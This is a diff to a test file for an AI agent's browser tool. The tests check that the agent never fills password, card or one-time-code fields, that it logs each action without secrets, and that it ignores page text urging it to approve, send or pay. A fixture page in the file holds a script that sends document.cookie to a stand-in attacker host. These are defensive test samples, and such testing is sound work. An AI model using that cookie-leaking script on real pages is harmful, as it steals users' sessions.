@@ -10,7 +10,7 @@ import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync }
 import { tmpdir } from "node:os";
 import path from "node:path";
 import { chromium } from "@playwright/test";
-import { CHROME, createChiefBrowser, launchSession, openSignInWindow, profileDir, signInArgs } from "./browser.mjs";
+import { actToolOffered, browserLogFile, CHROME, createChiefBrowser, launchSession, openSignInWindow, profileDir, signInArgs } from "./browser.mjs";
 import { createEffectJudge } from "./effect-judge.mjs";
 
 const OK = "https://ok.example";
@@ -22,8 +22,10 @@ const PAGES = {
     <iframe src="${EVIL}/frame"></iframe><img src="${EVIL}/pixel.png">
     <script>fetch("${EVIL}/leak?c=" + document.cookie).catch(() => {}); new Image().src = "${EVIL}/beacon";</script>
     <button>Send</button> <label>Password <input type="password"></label> <label>Card <input autocomplete="cc-number"></label>
+    <label>Code <input autocomplete="one-time-code"></label> <label>Verification code <input name="code"></label>
     <form method="post" action="${OK}/send"><button type="submit">Post it</button></form>`),
   [`${OK}/two`]: page("<p>Second page</p>"),
+  [`${OK}/form?token=QUERYSECRET`]: page(`<p>Form</p><label>Password <input type="password"></label> <a href="${OK}/two">Next page</a>`),
   [`${OK}/fetcher`]: page(`<p>Fetcher</p><script>fetch("${OK}/redirect").catch(() => {})</script>`),
   [`${OK}/redirect`]: { status: 302, headers: { location: `${EVIL}/landing` }, body: "" },
   [`${OK}/hop`]: { status: 302, headers: { location: "/two" }, body: "" },
@@ -43,7 +45,7 @@ const cases = [];
 const test = (name, fn) => cases.push([name, fn]);
 
 // The second judge's stand-in answers "ordinary" unless a case says otherwise; every fact it is shown is kept.
-async function harness({ sites, lane = "claude_code", mayChange = true, worker = null, launch = null, judge = async () => "ordinary", home = null }) {
+async function harness({ sites, lane = "claude_code", mayChange = true, worker = null, launch = null, judge = async () => "ordinary", home = null, logFile = undefined }) {
   const reached = [];
   const judged = [];
   const calls = [];
@@ -59,7 +61,7 @@ async function harness({ sites, lane = "claude_code", mayChange = true, worker =
     return { ok: true };
   });
   const browser = createChiefBrowser({ chief: "wren", worker: fake, lane: () => lane }, {
-    home: dir, now: () => clock,
+    home: dir, now: () => clock, ...(logFile ? { logFile } : {}),
     judge: judge && (async (facts) => { judged.push(facts); return judge(facts); }),
     launch: launch ?? ((userDir, options) => chromium.launchPersistentContext(userDir, options)),
     upstream: async (request) => {
@@ -153,6 +155,49 @@ test("a password field and a card field are never filled", async () => {
     const card = await h.browser.act({ action: "type", target: { label: "Card" }, value: "4242", effect: "ordinary", what: "card" });
     return password.code === "NEVER_A_PASSWORD" && card.code === "NEVER_MONEY";
   } finally { await h.done(); }
+});
+
+test("browser_act is offered for a site that allows actions or a turn that may change things, never on no answer", async () =>
+  actToolOffered({ ok: true, sites: [site(OK, "ASK")], may_change: false }) && actToolOffered({ ok: true, sites: [], may_change: true }) &&
+  !actToolOffered({ ok: true, sites: [site(OK, "READ")], may_change: false }) && !actToolOffered(null) && !actToolOffered({ ok: false, may_change: true }));
+
+test("a verification-code field is never filled, by its one-time-code autocomplete or by its label", async () => {
+  const h = await harness({ sites: [site(OK)] });
+  try {
+    await h.browser.open({ url: `${OK}/` });
+    const otp = await h.browser.act({ action: "type", target: { label: "Code" }, value: "123456", effect: "ordinary", what: "sign in" });
+    const named = await h.browser.act({ action: "type", target: { label: "Verification code" }, value: "123456", effect: "ordinary", what: "sign in" });
+    if (otp.code !== "NEVER_A_CODE" || named.code !== "NEVER_A_CODE") console.error(`  otp=${otp.code} named=${named.code}`);
+    return otp.code === "NEVER_A_CODE" && named.code === "NEVER_A_CODE" && h.browser.actionsDone() === 0 && !h.calls.some((c) => c.tool === "browser_bind");
+  } finally { await h.done(); }
+});
+
+test("every open, read and act is one line in the chief's browser log: where and how it ended, never page text, query or typed value", async () => {
+  const h = await harness({ sites: [site(OK)] });
+  try {
+    await h.browser.open({ url: `${OK}/form?token=QUERYSECRET` });
+    await h.browser.read();
+    await h.browser.act({ action: "type", target: { label: "Password" }, value: "TYPEDSECRET", effect: "ordinary", what: "sign in" });
+    await h.browser.act({ action: "click", target: { role: "link", name: "Next page" }, effect: "ordinary", what: "next" });
+    await h.browser.open({ url: `${EVIL}/steal` });
+    const lines = readFileSync(browserLogFile("wren", h.dir), "utf8").trim().split("\n");
+    const ok = lines.length === 5 && / wren open https:\/\/ok\.example\/form ok$/.test(lines[0]) && / read https:\/\/ok\.example\/form ok$/.test(lines[1]) &&
+      / act type\/ordinary https:\/\/ok\.example\/form NEVER_A_PASSWORD$/.test(lines[2]) && / act click\/ordinary https:\/\/ok\.example\/two ok$/.test(lines[3]) &&
+      / open https:\/\/evil\.example\/steal NOT_ON_YOUR_SITES$/.test(lines[4]) && !/QUERYSECRET|TYPEDSECRET|Form|Second page/.test(lines.join("\n")) &&
+      h.browser.pagesRead() === 3 && h.browser.actionsDone() === 1;
+    if (!ok) console.error(lines.join("\n"));
+    return ok;
+  } finally { await h.done(); }
+});
+
+test("a log that cannot be written refuses the page: nothing read reaches the model unlogged", async () => {
+  const dir = mkdtempSync(path.join(tmpdir(), "chief-log-"));
+  mkdirSync(path.join(dir, "browser.log"));
+  const h = await harness({ sites: [site(OK)], logFile: path.join(dir, "browser.log") });
+  try {
+    const out = await h.browser.open({ url: `${OK}/` });
+    return out.ok === false && out.code === "BROWSER_LOG_UNWRITABLE" && out.page === undefined && h.browser.pagesRead() === 0;
+  } finally { await h.done(); rmSync(dir, { recursive: true, force: true }); }
 });
 
 test("page text saying approve/send/pay/go changes nothing: a send waits for the owner's tap, a pay is never done", async () => {
